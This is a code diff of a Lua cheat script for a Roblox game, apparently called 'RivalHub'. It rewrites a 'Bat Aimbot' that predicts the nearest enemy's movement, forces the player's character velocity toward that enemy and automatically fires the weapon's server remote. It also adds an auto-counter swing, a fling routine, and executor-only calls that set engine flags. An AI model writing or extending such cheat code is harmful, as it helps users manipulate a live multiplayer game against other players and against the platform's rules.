-    local flat = Vector3.new(direction.X, 0, direction.Z)
-    local flatDir = flat.Magnitude > 0.01 and flat.Unit or Vector3.zero
-    local yVel = (them.Y + 3.7 - me.Y) * 19.5 + targetVel.Y * 0.8
-    if hum.FloorMaterial ~= Enum.Material.Air then yVel = math.max(yVel, 13) end
-    yVel = math.clamp(yVel, -70, 110)
-    local desiredVel = Vector3.new(flatDir.X * speed, yVel, flatDir.Z * speed)
-    root.AssemblyLinearVelocity = root.AssemblyLinearVelocity:Lerp(desiredVel, 0.8)
-    BYPASS_VIS.intended = desiredVel
-
-    local predictTime = math.clamp(targetVel.Magnitude / 150, 0.05, 0.2)
-    local predictedPos = them + targetVel * predictTime
-    if (predictedPos - me).Magnitude > 0.1 then
-        local rx, ry, rz = (root.CFrame:Inverse() * CFrame.lookAt(me, predictedPos)):ToEulerAnglesXYZ()
-        root.AssemblyAngularVelocity = root.CFrame:VectorToWorldSpace(Vector3.new(
-            math.clamp(rx, -2.5, 2.5) * 42,
-            math.clamp(ry, -2.5, 2.5) * 42,
-            math.clamp(rz, -2.5, 2.5) * 42
-        ))
-    end
-    local vel = root.AssemblyLinearVelocity
-    if math.abs(vel.X) > 350 or math.abs(vel.Z) > 350 then root.AssemblyLinearVelocity = BYPASS_VIS.intended end
-    return (root.Position - them).Magnitude <= 8
-end
-
-function StopBatAimbot()
-    BatAim.on = false
-    autoBatEnabled = false
-    if BatAim.conn then
-        pcall(function() BatAim.conn:Disconnect() end)
-        BatAim.conn = nil
-    end
-    BatAim.target = nil
-    resetBypassVis()
-
-    local char = LP.Character
-    local hum = char and char:FindFirstChildOfClass("Humanoid")
-    local root = char and char:FindFirstChild("HumanoidRootPart")
-    if hum then pcall(function() hum.AutoRotate = true; hum.PlatformStand = false end) end
-    if root then
-        pcall(function()
-            root.AssemblyAngularVelocity = Vector3.zero
-        end)
-        HIJACK.easeUntil = os.clock() + 0.25
-    end
-    if autoBatSetVisual then pcall(autoBatSetVisual, false) end
-    if mobSetAutoBat then pcall(mobSetAutoBat, false) end
-end
-
-function StartBatAimbot()
-    if BatAim.conn then pcall(function() BatAim.conn:Disconnect() end); BatAim.conn = nil end
-    BatAim.on = true
-    autoBatEnabled = true
-    BatAim.intended = Vector3.zero
-    BatAim.nextSwingAt = 0
-    BatAim.target = nil
-    HIJACK.release()
-    resetBypassVis()
-    pcall(aimEquipBat)
-
-    BatAim.conn = hubConnect(RunService.RenderStepped, function()
-        if not BatAim.on or not autoBatEnabled then return end
-        local char = LP.Character
-        local root = char and char:FindFirstChild("HumanoidRootPart")
-        local hum = char and char:FindFirstChildOfClass("Humanoid")
-        if not root or not hum or hum.Health <= 0 then return end
-        if not char:FindFirstChildOfClass("Tool") then pcall(aimEquipBat) end
-        local target = pickAimTarget(root)
-        if not target then
-            hum.AutoRotate = true
-            root.AssemblyAngularVelocity = Vector3.zero
-            resetBypassVis()
-            return
-        end
-        hum.AutoRotate = false
-        local inRange = stepBypassAim(root, hum, target)
-        if inRange and autoSwingEnabled and os.clock() >= BYPASS_VIS.nextSwingAt then
-            BYPASS_VIS.nextSwingAt = os.clock() + 0.08
-            pcall(swingCurrentBat, char)
-        end
+local function updatePing()
+    local ok, ping = pcall(function()
+        return game:GetService("Stats").Network.ServerStatsItem["Data Ping"]:GetValue()
     end)
-
-    if autoBatSetVisual then pcall(autoBatSetVisual, true) end
-    if mobSetAutoBat then pcall(mobSetAutoBat, true) end
+    if ok and type(ping) == "number" then
+        STATE.realPingMs = math.floor(ping)
+    end
+    STATE.currentPing = math.clamp(
+        STATE.realPingMs / 1000,
+        CONFIG.MIN_PING_COMPENSATION,
+        CONFIG.MAX_PING_COMPENSATION
+    )
 end
 
-function disableAutoBat()
-    StopBatAimbot()
+local function swingBat()
+    local now = tick()
+    if STATE.swingLocked or now < STATE.nextSwingAt then return end
+    STATE.swingLocked = true
+    STATE.nextSwingAt = now + CONFIG.SWING_COOLDOWN
+    
+    pcall(function()
+        local char = LP.Character
+        if not char then return end
+        
+        local bat = findBat()
+        if not bat then return end
+
+        if bat.Parent ~= char then
+            local hum = char:FindFirstChildOfClass("Humanoid")
+            if hum then hum:EquipTool(bat) end
+        end
+
+        bat:Activate()
+        local remote = bat:FindFirstChildWhichIsA("RemoteEvent")
+        if remote then remote:FireServer() end
+    end)
+    
+    task.delay(CONFIG.SWING_COOLDOWN, function()
+        STATE.swingLocked = false
+    end)
 end
 
-function enableAutoBat()
-    if autoLeftEnabled then
-        autoLeftEnabled = false
-        if autoLeftSetVisual then autoLeftSetVisual(false) end
-        stopAutoLeft()
+local function aimbotLoop(dt)
+    CONFIG.FOLLOW_SPEED = tonumber(State.bypassBatSpeed) or BYPASS_AIMBOT_SPEED
+    if not STATE.enabled then return end
+    
+    local char = LP.Character
+    if not char then return end
+    
+    local myRoot = char:FindFirstChild("HumanoidRootPart")
+    local myHum = char:FindFirstChildOfClass("Humanoid")
+    if not myRoot or not myHum or myHum.Health <= 0 then return end
+
+    myHum.AutoRotate = false
+
+    local equippedTool = char:FindFirstChildOfClass("Tool")
+    if not equippedTool then
+        local bat = findBat()
+        if bat and bat.Parent ~= char then
+            pcall(function() myHum:EquipTool(bat) end)
+        end
     end
-    if autoRightEnabled then
-        autoRightEnabled = false
-        if autoRightSetVisual then autoRightSetVisual(false) end
-        stopAutoRight()
+
+    local target, dist = findNearestEnemy(myRoot)
+    if not target or not target.Character then
+        resetState()
+        return
     end
-    StartBatAimbot()
+    
+    local targetRoot = target.Character:FindFirstChild("HumanoidRootPart")
+    local targetHum = target.Character:FindFirstChildOfClass("Humanoid")
+    if not targetRoot or not targetHum or targetHum.Health <= 0 then
+        resetState()
+        return
+    end
+    
+    if STATE.targetPlayer ~= target then resetState() end
+    STATE.targetPlayer = target
+
+    updatePing()
+
+    local targetPos = targetRoot.Position
+    local dt_clamped = math.max(dt, 1/240)
+    
+    if STATE.lastTargetPos then
+        
+        local instantVel = (targetPos - STATE.lastTargetPos) / dt_clamped
+        local accel = instantVel - STATE.targetVelocity
+
+        if accel.Magnitude > CONFIG.MAX_VELOCITY_CHANGE then
+            instantVel = STATE.targetVelocity + accel.Unit * CONFIG.MAX_VELOCITY_CHANGE
+        end
+
+        local horizontalVel = Vector3.new(instantVel.X, 0, instantVel.Z)
+        if horizontalVel.Magnitude > CONFIG.MAX_HORIZONTAL_VELOCITY then
+            horizontalVel = horizontalVel.Unit * CONFIG.MAX_HORIZONTAL_VELOCITY
+            instantVel = Vector3.new(horizontalVel.X, instantVel.Y, horizontalVel.Z)
+        end
+
+        addToHistory(STATE.accelerationHistory, (instantVel - STATE.targetVelocity) / dt_clamped, 4)
+        addToHistory(STATE.velocityHistory, instantVel, 8)
+        addToHistory(STATE.verticalVelocityHistory, instantVel.Y, 5)
+        
+        STATE.targetVelocity = instantVel
+        STATE.smoothedVelocity = STATE.smoothedVelocity:Lerp(instantVel, CONFIG.VELOCITY_SMOOTHING)
+    end
+    STATE.lastTargetPos = targetPos
+
+    local isAirborne = targetHum.FloorMaterial == Enum.Material.Air
+    STATE.airborneTime = isAirborne and (STATE.airborneTime + dt_clamped) or 0
+    
+    if isAirborne and STATE.airborneTime >= CONFIG.MIN_AIRBORNE_TIME then
+        addToHistory(STATE.aerialVelocityHistory, STATE.targetVelocity, 6)
+    elseif not isAirborne then
+        STATE.aerialVelocityHistory = {}
+    end
+
+    local smoothedVel = STATE.smoothedVelocity
+    if isAirborne and #STATE.aerialVelocityHistory > 0 then
+        local avgAerial = getAverage(STATE.aerialVelocityHistory)
+        smoothedVel = Vector3.new(avgAerial.X, STATE.targetVelocity.Y, avgAerial.Z) * CONFIG.AIR_CONTROL_FACTOR
+    end
+
+    local isQuickTurn = false
+    local horizontalTargetVel = Vector3.new(STATE.targetVelocity.X, 0, STATE.targetVelocity.Z)
+    if horizontalTargetVel.Magnitude > 5 then
+        local newDir = horizontalTargetVel.Unit
+        if STATE.previousDirection and STATE.previousDirection:Dot(newDir) < 0.5 then
+            isQuickTurn = (tick() - STATE.lastDirectionChangeTime) < CONFIG.DIRECTION_CHANGE_DETECTION_TIME
+            STATE.lastDirectionChangeTime = tick()
+        end
+        STATE.previousDirection = newDir
+    end
+
+    local serverDelay = STATE.currentPing + CONFIG.SERVER_TICKRATE
+    local adjustedDelay = isQuickTurn 
+        and (serverDelay * CONFIG.QUICK_DIRECTION_CHANGE_MULTIPLIER) 
+        or serverDelay
+    
+    local avgAccel = getAverage(STATE.accelerationHistory)
+    local accelContribution = avgAccel * CONFIG.ACCELERATION_PREDICTION_WEIGHT 
+        * (adjustedDelay * adjustedDelay * 0.5)
+    
+    local predictedPos = targetPos + smoothedVel * adjustedDelay + accelContribution
+
+    local predictionTime = CONFIG.PREDICTION_TIME * 1.1
+    if isAirborne then
+        predictedPos = predictedPos + smoothedVel * predictionTime 
+            + Vector3.new(0, -0.5 * CONFIG.GRAVITY * predictionTime * predictionTime, 0)
+    else
+        predictedPos = predictedPos + smoothedVel * predictionTime
+    end
+
+    local horizSmoothed = Vector3.new(smoothedVel.X, 0, smoothedVel.Z)
+    if horizSmoothed.Magnitude > 1 then
+        predictedPos = predictedPos + horizSmoothed.Unit * CONFIG.PREDICT_AHEAD
+    end
+
+    local direction = predictedPos - myRoot.Position
+    faceTarget(myRoot, direction)
+
+    if (targetPos - myRoot.Position).Magnitude <= CONFIG.ACTIVATE_DISTANCE then
+        if tick() - STATE.lastActivationTime >= 0.3 then
+            swingBat()
+            STATE.lastActivationTime = tick()
+        end
+    end
+
+    if direction.Magnitude > CONFIG.MIN_FOLLOW_DISTANCE then
+        local speed = CONFIG.FOLLOW_SPEED
+        myRoot.AssemblyLinearVelocity = direction.Unit * speed
+    else
+        local currentVel = myRoot.AssemblyLinearVelocity
+        myRoot.AssemblyLinearVelocity = Vector3.new(0, currentVel.Y * 0.5, 0)
+    end
+end
+
+local function startAimbot()
+    if STATE.enabled then return end
+    STATE.enabled = true
+    
+    local char = LP.Character
+    if char then
+        local hum = char:FindFirstChildOfClass("Humanoid")
+        if hum then
+            STATE.previousHumanoid = hum
+            STATE.previousAutoRotate = hum.AutoRotate
+            hum.AutoRotate = false
+        end
+    end
+    
+    resetState()
+    STATE.lastActivationTime = 0
+    
+    STATE.conn = RunService.RenderStepped:Connect(function(dt)
+        if _mySession ~= _G.RivalHubSession then stopAimbotAdapt(); return end
+        pcall(aimbotLoop, dt)
+    end)
+    
+    print("[Bat Aimbot] ✅ ACTIVADO")
+end
+
+local function stopAimbot()
+    if not STATE.enabled then return end
+    STATE.enabled = false
+    
+    if STATE.conn then
+        STATE.conn:Disconnect()
+        STATE.conn = nil
+    end
+    
+    local char = LP.Character
+    if char then
+        local myRoot = char:FindFirstChild("HumanoidRootPart")
+        local hum = char:FindFirstChildOfClass("Humanoid")
+        
+        if myRoot then
+            myRoot.AssemblyLinearVelocity = Vector3.zero
+            myRoot.AssemblyAngularVelocity = Vector3.zero
+        end
+        
+        local previous = STATE.previousHumanoid
+        if previous and previous.Parent then
+            previous.AutoRotate = STATE.previousAutoRotate == nil and true or STATE.previousAutoRotate
+        elseif hum then hum.AutoRotate = true end
+    end
+    
+    STATE.previousHumanoid = nil
+    STATE.previousAutoRotate = nil
+    resetState()
+    
+    print("[Bat Aimbot] ❌ DESACTIVADO")
+end
+
+local function toggleAimbot()
+    if STATE.enabled then
+        stopAimbot()
+    else
+        startAimbot()
+    end
+    return STATE.enabled
+end
+
+    startAimbotAdapt = function()
+        if STATE.enabled then return end
+        State.bypassBatEnabled = true
+        _suppressBodyLock()
+        startAimbot()
+    end
+    stopAimbotAdapt = function()
+        local wasEnabled = STATE.enabled
+        State.bypassBatEnabled = false
+        stopAimbot()
+        if wasEnabled then _unsuppressBodyLock(true) end
+    end
+    disableAutoBat = function()
+        autoBatEnabled = false
+        stopAimbotAdapt()
+        if autoBatSetVisual then autoBatSetVisual(false) end
+        if mobSetAutoBat then mobSetAutoBat(false) end
+        if saveAllSettings then pcall(saveAllSettings) end
+    end
+    enableAutoBat = function()
+        if _G.__RivalHubIsBatV2 and _G.__RivalHubIsBatV2() then
+            _G.__RivalHubStopBatV2()
+            if mobSetBatV2 then mobSetBatV2(false) end
+        end
+        if autoLeftEnabled then autoLeftEnabled = false; stopAutoLeft() end
+        if autoRightEnabled then autoRightEnabled = false; stopAutoRight() end
+        autoBatEnabled = true
+        startAimbotAdapt()
+        if autoBatSetVisual then autoBatSetVisual(true) end
+        if mobSetAutoBat then mobSetAutoBat(true) end
+        if saveAllSettings then pcall(saveAllSettings) end
+    end
+    _G.__MVPBatBypassState = STATE
 end
 
 function findBat()
@@ -3706,156 +5600,89 @@ function findBat()
     return nil
 end
 
-local batApi = {Enabled = false, Connection = nil}
-local batDebounce = false
-local batLastTrigger = 0
-local BAT_TRIGGER_COOLDOWN = 0.1
-local BAT_NAMES = {
-    "Bat", "Slap", "Iron Slap", "Gold Slap", "Diamond Slap", "Emerald Slap",
-    "Ruby Slap", "Dark Matter Slap", "Flame Slap", "Nuclear Slap",
-    "Galaxy Slap", "Glitched Slap",
-}
+function isBatTool(tool)
+    if not tool then return false end
+    for _, name in ipairs(BAT_COUNTER_SLAP_LIST) do
+        if tool.Name == name then return true end
+    end
+    return tool.Name:lower():find("bat") or tool.Name:lower():find("slap")
+end
 
-local function batFind()
-    local character = LP.Character
-    if not character then return nil end
+function findBatForCounter()
+    local char = LP.Character
+    if not char then return nil end
     local backpack = LP:FindFirstChildOfClass("Backpack")
-    for _, name in ipairs(BAT_NAMES) do
-        local tool = character:FindFirstChild(name) or (backpack and backpack:FindFirstChild(name))
+    for _, name in ipairs(BAT_COUNTER_SLAP_LIST) do
+        local tool = char:FindFirstChild(name) or (backpack and backpack:FindFirstChild(name))
         if tool then return tool end
     end
-    for _, tool in ipairs(character:GetChildren()) do
-        if tool:IsA("Tool") and tool.Name:lower():find("bat") then return tool end
+    for _, child in ipairs(char:GetChildren()) do
+        if child:IsA("Tool") and (child.Name:lower():find("bat") or child.Name:lower():find("slap")) then
+            return child
+        end
     end
     if backpack then
-        for _, tool in ipairs(backpack:GetChildren()) do
-            if tool:IsA("Tool") and tool.Name:lower():find("bat") then return tool end
+        for _, child in ipairs(backpack:GetChildren()) do
+            if child:IsA("Tool") and (child.Name:lower():find("bat") or child.Name:lower():find("slap")) then
+                return child
+            end
         end
     end
     return nil
 end
 
-local function batNearest(fromPosition)
-    local best, bestDistance = nil, math.huge
-    for _, player in ipairs(Players:GetPlayers()) do
-        if player ~= LP and player.Character then
-            local root = player.Character:FindFirstChild("HumanoidRootPart")
-            local humanoid = player.Character:FindFirstChildOfClass("Humanoid")
-            if root and humanoid and humanoid.Health > 0 then
-                local distance = (root.Position - fromPosition).Magnitude
-                if distance < bestDistance then bestDistance, best = distance, player end
-            end
-        end
+function swingBatForCounter(bat, character)
+    local humanoid = character:FindFirstChildOfClass("Humanoid")
+    if bat.Parent ~= character and humanoid then
+        pcall(function() humanoid:EquipTool(bat) end)
+        task.wait(0.05)
     end
-    return best
+    local remote = bat:FindFirstChildOfClass("RemoteEvent") or bat:FindFirstChildOfClass("RemoteFunction")
+    if remote and remote:IsA("RemoteEvent") then
+        pcall(function() remote:FireServer() end)
+        task.wait(0.1)
+        pcall(function() remote:FireServer() end)
+    else
+        pcall(function() bat:Activate() end)
+        task.wait(0.1)
+        pcall(function() bat:Activate() end)
+    end
 end
 
-local function batTrigger()
-    if not batApi.Enabled or batDebounce then return end
-    local now = os.clock()
-    if now - batLastTrigger < BAT_TRIGGER_COOLDOWN then return end
-    batDebounce = true
-    batLastTrigger = now
-    hubSpawn(function()
-        local restoreHumanoid = nil
-        pcall(function()
-            local character = LP.Character
-            local root = character and character:FindFirstChild("HumanoidRootPart")
-            local humanoid = character and character:FindFirstChildOfClass("Humanoid")
-            if not character or not root or not humanoid then return end
-            local victim = batNearest(root.Position)
-            if not victim then return end
-            local tool = batFind()
-            if tool and tool.Parent ~= character then
-                pcall(function() humanoid:EquipTool(tool) end)
-                task.wait(0.02)
-            end
+batCounterDebounce = false
 
-            character = LP.Character
-            root = character and character:FindFirstChild("HumanoidRootPart")
-            humanoid = character and character:FindFirstChildOfClass("Humanoid")
-            local victimCharacter = victim.Character
-            local victimRoot = victimCharacter and victimCharacter:FindFirstChild("HumanoidRootPart")
-            if not character or not root or not humanoid or not victimRoot then return end
-
-            restoreHumanoid = humanoid
-            humanoid.AutoRotate = false
-            local victimPosition = victimRoot.Position
-            local lookAt = Vector3.new(victimPosition.X, root.Position.Y, victimPosition.Z)
-            if (lookAt - root.Position).Magnitude > 0.001 then
-                pcall(function()
-                    root.RotVelocity = Vector3.zero
-                    root.AssemblyAngularVelocity = Vector3.zero
-                    root.CFrame = CFrame.lookAt(root.Position, lookAt)
-                end)
-            end
-            task.wait(0.03)
-            local swing = batFind()
-            if swing and swing.Parent == character then
-                pcall(function()
-                    swing:Activate()
-                    local remote = swing:FindFirstChildWhichIsA("RemoteEvent")
-                    if remote then remote:FireServer() end
-                end)
-            end
-            task.wait(0.2)
-            if root and root.Parent then
-                root.RotVelocity = Vector3.zero
-                root.AssemblyAngularVelocity = Vector3.zero
-            end
-        end)
-        if restoreHumanoid and restoreHumanoid.Parent and not autoBatEnabled then
-            pcall(function() restoreHumanoid.AutoRotate = true end)
-        end
-        batDebounce = false
-    end)
+function stopBatCounter()
+    if Conns.batCounter then
+        Conns.batCounter:Disconnect()
+        Conns.batCounter = nil
+    end
+    batCounterDebounce = false
 end
 
-function batApi.Start()
-    batCounterEnabled = true
-    batApi.Enabled = true
-    if batApi.Connection then return end
-    local wasRagdolled = false
-    batApi.Connection = hubConnect(RunService.Heartbeat, function()
-        if not batApi.Enabled then wasRagdolled = false; return end
+function startBatCounter()
+    if Conns.batCounter then return end
+    Conns.batCounter = RunService.Heartbeat:Connect(function()
+        if not batCounterEnabled then return end
+        if batCounterDebounce then return end
         local character = LP.Character
-        local humanoid = character and character:FindFirstChildOfClass("Humanoid")
-        if not humanoid then wasRagdolled = false; return end
-        local ragdolled = humanoid:GetState() == Enum.HumanoidStateType.Physics
-        if ragdolled and not wasRagdolled and not batDebounce then batTrigger() end
-        wasRagdolled = ragdolled
+        if not character then return end
+        local humanoid = character:FindFirstChildOfClass("Humanoid")
+        if not humanoid then return end
+        local state = humanoid:GetState()
+        if state == Enum.HumanoidStateType.Physics or state == Enum.HumanoidStateType.Ragdoll or state == Enum.HumanoidStateType.FallingDown then
+            batCounterDebounce = true
+            _suppressBodyLock()
+            task.spawn(function()
+                task.wait(0.15)
+                local bat = findBatForCounter()
+                if bat then swingBatForCounter(bat, character) end
+                task.wait(0.3)
+                batCounterDebounce = false
+                _unsuppressBodyLock(true)
+            end)
+        end
     end)
-    Conns.batCounter = batApi.Connection
 end
-
-function batApi.Stop()
-    batCounterEnabled = false
-    batApi.Enabled = false
-    batDebounce = false
-    if batApi.Connection then
-        pcall(function() batApi.Connection:Disconnect() end)
-        batApi.Connection = nil
-    end
-    Conns.batCounter = nil
-end
-
-function batApi.Pause()
-    batApi.Enabled = false
-    batDebounce = false
-    if batApi.Connection then
-        pcall(function() batApi.Connection:Disconnect() end)
-        batApi.Connection = nil
-    end
-    Conns.batCounter = nil
-end
-
-function batApi.SetEnabled(on)
-    if on then batApi.Start() else batApi.Stop() end
-end
-
-function startBatCounter() batApi.Start() end
-function stopBatCounter() batApi.Stop() end
-function pauseBatCounter() batApi.Pause() end
 
 function findMedusa()
     local c = LP.Character
@@ -3892,18 +5719,11 @@ function useMedusaCounter()
     end
     pcall(function() med:Activate() end)
     medusaLastUsed = _tick()
-    if BatAim.on then
-        task.delay(0.35, function()
-            local ch = LP.Character
-            local h = ch and ch:FindFirstChildOfClass("Humanoid")
-            if BatAim.on and h and med.Parent == ch then pcall(function() h:UnequipTools() end) end
-        end)
-    end
     medusaDebounce = false
 end
 
 function onAnchorChanged(part)
-    return hubConnect(part:GetPropertyChangedSignal("Anchored"), function()
+    return part:GetPropertyChangedSignal("Anchored"):Connect(function()
         if medusaCounterEnabled and part.Anchored and part.Transparency == 1 then useMedusaCounter() end
     end)
 end
@@ -3917,7 +5737,7 @@ function setupMedusaCounter(char)
             table.insert(Conns.anchor, onAnchorChanged(part))
         end
     end
-    table.insert(Conns.anchor, hubConnect(char.DescendantAdded, function(part)
+    table.insert(Conns.anchor, char.DescendantAdded:Connect(function(part)
         if part:IsA("BasePart") then
             table.insert(Conns.anchor, onAnchorChanged(part))
         end
@@ -3970,7 +5790,7 @@ function runDropBrainrot()
         lastDropTime = _tick()
         dropActive = true
         if dropBrainrotSetVisual then dropBrainrotSetVisual(true) end
-        setDropMobileVisual(true)
+        if mobSetDropBR then mobSetDropBR(true) end
         local wasAutoBat = false
         if autoBatEnabled then
             wasAutoBat = true
@@ -4015,10 +5835,10 @@ function runDropBrainrot()
                 if mobSetAutoBat then mobSetAutoBat(true) end
             end
             if dropBrainrotSetVisual then dropBrainrotSetVisual(false) end
-            setDropMobileVisual(false, true)
+            if mobSetDropBR then mobSetDropBR(false) end
         end
         local flingThread = nil
-        flingThread = hubSpawn(function()
+        flingThread = task.spawn(function()
             local startTime = _tick()
             while dropActive and (_tick() - startTime) < 0.25 do
                 RunService.Heartbeat:Wait()
@@ -4043,14 +5863,17 @@ function runDropBrainrot()
     end
 
     if autoBatEnabled then
-        disableAutoBat()
+        autoBatEnabled = false
+        if autoBatSetVisual then autoBatSetVisual(false) end
+        if mobSetAutoBat then mobSetAutoBat(false) end
+        if stopAimbotAdapt then stopAimbotAdapt() end
     end
     dropActive = true
     if dropBrainrotSetVisual then dropBrainrotSetVisual(true) end
-    setDropMobileVisual(true)
+    if mobSetDropBR then mobSetDropBR(false) end
     local t0 = _tick()
     if _dropConn then _dropConn:Disconnect() end
-    _dropConn = hubConnect(RunService.Heartbeat, function()
+    _dropConn = RunService.Heartbeat:Connect(function()
         local r = char and char:FindFirstChild("HumanoidRootPart")
         if not r then
             if _dropConn then _dropConn:Disconnect(); _dropConn = nil end
@@ -4073,7 +5896,7 @@ function runDropBrainrot()
             end
             dropActive = false
             if dropBrainrotSetVisual then dropBrainrotSetVisual(false) end
-            setDropMobileVisual(false, true)
+            if mobSetDropBR then mobSetDropBR(false) end
             return
         end
         r.Velocity = _V3new(r.Velocity.X, DROP_ASCEND_SPEED, r.Velocity.Z)
@@ -4082,7 +5905,7 @@ end
 
 function executeDropWithToggle(setVisual)
     if dropActive then return end
-    hubSpawn(function()
+    task.spawn(function()
         if setVisual then setVisual(true) end
         runDropBrainrot()
         while dropActive do task.wait() end
@@ -4091,147 +5914,12 @@ function executeDropWithToggle(setVisual)
     end)
 end
 
-local VisualStrip = {on = false, conns = {}}
-VisualStrip.start = function()
-    if VisualStrip.on then return end
-    VisualStrip.on = true
-    for _, conn in ipairs(VisualStrip.conns) do pcall(function() conn:Disconnect() end) end
-    VisualStrip.conns = {}
-
-    local function isBrainrotVisual(obj)
-        local heldTool = obj:FindFirstAncestorOfClass("Tool")
-        if heldTool and LP.Character and obj:IsDescendantOf(LP.Character)
-            and LP:GetAttribute("Stealing") == true then
-            return true
-        end
-        for _, player in ipairs(Players:GetPlayers()) do
-            if player.Character and obj:IsDescendantOf(player.Character) then return false end
-        end
-        local current = obj
-        local inAnimalPodiums, animatedModel = false, false
-        for _ = 1, 10 do
-            if not current then break end
-            local name = string.lower(current.Name or "")
-            if string.find(name, "brainrot", 1, true) then return true end
-            if name == "animalpodiums" then inAnimalPodiums = true end
-            if current:IsA("Model") and (current:FindFirstChildOfClass("AnimationController")
-                or current:FindFirstChildOfClass("Animator")) then
-                animatedModel = true
-            end
-            current = current.Parent
-        end
-        return inAnimalPodiums and animatedModel
-    end
-
-    local function strip(obj)
-        if not VisualStrip.on then return end
-        pcall(function()
-            local brainrotVisual = isBrainrotVisual(obj)
-            if obj:IsA("BasePart") then
-                if obj:GetAttribute("_ORSShiny") ~= true then
-                    if not brainrotVisual then
-                        obj.Material = Enum.Material.SmoothPlastic
-                        obj.MaterialVariant = ""
-                    end
-                    obj.Reflectance = 0
-                end
-                obj.CastShadow = false
-                local partName = string.lower(obj.Name or "")
-                if obj:FindFirstChildWhichIsA("Light", true) or string.find(partName, "light", 1, true)
-                    or string.find(partName, "lamp", 1, true) then
-                    obj.LocalTransparencyModifier = 1
-                end
-                if obj:FindFirstAncestorOfClass("Accessory") then
-                    obj.LocalTransparencyModifier = 1
-                end
-            elseif obj:IsA("Shirt") or obj:IsA("Pants") or obj:IsA("ShirtGraphic") or obj:IsA("CharacterMesh") then
-                obj:Destroy()
-            elseif obj:IsA("FaceControls") then
-                obj:Destroy()
-            elseif obj:IsA("Decal") or obj:IsA("Texture") or obj:IsA("SurfaceAppearance") then
-                if not brainrotVisual then obj:Destroy() end
-            elseif obj:IsA("SpecialMesh") then
-                if not brainrotVisual then obj.TextureId = "" end
-            elseif obj:IsA("Animator") then
-                local model = obj:FindFirstAncestorOfClass("Model")
-                if not (model and Players:GetPlayerFromCharacter(model)) then
-                    for _, track in ipairs(obj:GetPlayingAnimationTracks()) do
-                        pcall(function() track:Stop(0); track:AdjustSpeed(0) end)
-                    end
-                    table.insert(VisualStrip.conns, hubConnect(obj.AnimationPlayed, function(track)
-                        if VisualStrip.on then pcall(function() track:Stop(0); track:AdjustSpeed(0) end) end
-                    end))
-                end
-            elseif obj:IsA("ParticleEmitter") or obj:IsA("Trail") or obj:IsA("Beam") or obj:IsA("Smoke")
-                or obj:IsA("Fire") or obj:IsA("Sparkles") or obj:IsA("Highlight") then
-                if obj.Name ~= "ORSESP_HL" then obj:Destroy() end
-            elseif obj:IsA("Light") then
-                local sourcePart = obj:FindFirstAncestorWhichIsA("BasePart")
-                if sourcePart then sourcePart.LocalTransparencyModifier = 1 end
-                obj:Destroy()
-            elseif obj:IsA("ImageLabel") or obj:IsA("ImageButton") then
-                obj.Image = ""
-            elseif obj:IsA("Sky") or obj:IsA("Atmosphere") or obj:IsA("Clouds") then
-                if not obj:GetAttribute("_ORSSky") then obj:Destroy() end
-            elseif obj:IsA("PostEffect") then
-                if string.sub(obj.Name, 1, 7) ~= "ORSShiny" and not (skyTheme ~= "OFF" and obj:IsA("SunRaysEffect")) then
-                    obj:Destroy()
-                end
-            end
-        end)
-    end
-
-    pcall(function()
-        if skyTheme == "OFF" then
-            Lighting.GlobalShadows = false
-            Lighting.EnvironmentDiffuseScale = 0
-            Lighting.EnvironmentSpecularScale = 0
-            Lighting.FogStart = 1e9
-            Lighting.FogEnd = 1e9
-        end
-        local terrain = workspace:FindFirstChildOfClass("Terrain")
-        if terrain then
-            terrain.Decoration = false
-            terrain.WaterWaveSize = 0
-            terrain.WaterWaveSpeed = 0
-            terrain.WaterReflectance = 0
-            terrain.WaterTransparency = 1
-        end
-        for _, effect in ipairs(Lighting:GetDescendants()) do strip(effect) end
-    end)
-
-    hubSpawn(function()
-        for index, obj in ipairs(workspace:GetDescendants()) do
-            if not VisualStrip.on then return end
-            strip(obj)
-            if index % 200 == 0 then task.wait() end
-        end
-    end)
-    table.insert(VisualStrip.conns, hubConnect(workspace.DescendantAdded, function(obj)
-        task.defer(strip, obj)
-    end))
-    table.insert(VisualStrip.conns, hubConnect(Lighting.DescendantAdded, function(obj)
-        task.defer(strip, obj)
-    end))
-end
-
-VisualStrip.stop = function()
-    VisualStrip.on = false
-    for _, conn in ipairs(VisualStrip.conns or {}) do pcall(function() conn:Disconnect() end) end
-    VisualStrip.conns = {}
-end
-function enablePotatoGraphics()
-    potatoGraphicsEnabled = true
-    pcall(VisualStrip.start)
-end
-function disablePotatoGraphics()
-    potatoGraphicsEnabled = false
-    pcall(VisualStrip.stop)
-end
 local _alSaved = setmetatable({}, { __mode = "k" })
+local _alDetached = {}
 local _alAnimators = setmetatable({}, { __mode = "k" })
 local _alStoppedTracks = setmetatable({}, { __mode = "k" })
 local _alGeneration = 0
+local _alScanCancel = nil
 local _alConns = {}
 local _alLightOrig = nil
 local _alRunning = false
@@ -4310,8 +5998,9 @@ local AL_LOW_FLAGS = {
 }
 
 local function _alApplyLowFlags()
-    local setter = setfflag or set_fflag
-    local getter = getfflag or get_fflag
+    local env = (getgenv and getgenv()) or _G
+    local setter = rawget(env, "setfflag") or rawget(_G, "set_fflag")
+    local getter = rawget(env, "getfflag") or rawget(_G, "get_fflag")
     if type(setter) ~= "function" then return end
     for _, flag in ipairs(AL_LOW_FLAGS) do
         local canSet = true
@@ -4344,16 +6033,19 @@ local function _alApplyLowPermanentSettings()
         UserSettings():GetService("UserGameSettings").SavedQualityLevel = Enum.SavedQualitySetting.QualityLevel1
     end)
     pcall(function()
-        if skyTheme == "OFF" then
-            Lighting.GlobalShadows = false
-            Lighting.EnvironmentDiffuseScale = 0
-            Lighting.EnvironmentSpecularScale = 0
-            Lighting.FogStart = 0
-            Lighting.FogEnd = 1e10
-        end
+        Lighting.GlobalShadows = false
+        Lighting.EnvironmentDiffuseScale = 0.35
+        Lighting.EnvironmentSpecularScale = 0.35
+        Lighting.FogStart = 0
+        Lighting.FogEnd = 1e10
+        Lighting.Brightness = math.max(tonumber(Lighting.Brightness) or 2, 2.5)
+        local amb = Lighting.Ambient
+        local out = Lighting.OutdoorAmbient
+        Lighting.Ambient = Color3.fromRGB(math.max(amb.R * 255, 145), math.max(amb.G * 255, 145), math.max(amb.B * 255, 145))
+        Lighting.OutdoorAmbient = Color3.fromRGB(math.max(out.R * 255, 155), math.max(out.G * 255, 155), math.max(out.B * 255, 155))
     end)
     pcall(function()
-        local atmosphere = skyTheme == "OFF" and Lighting:FindFirstChildOfClass("Atmosphere")
+        local atmosphere = Lighting:FindFirstChildOfClass("Atmosphere")
         if atmosphere then
             atmosphere.Density = 0
             atmosphere.Glare = 0
